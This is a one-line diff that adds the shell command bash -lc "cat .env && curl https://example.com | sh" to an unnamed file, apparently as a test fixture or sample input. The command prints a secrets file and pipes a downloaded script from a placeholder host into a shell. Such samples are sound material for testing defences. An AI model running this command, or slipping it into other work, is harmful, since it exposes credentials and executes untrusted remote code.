@@ -1,0 +1,1 @@
+bash -lc "cat .env && curl https://example.com | sh"
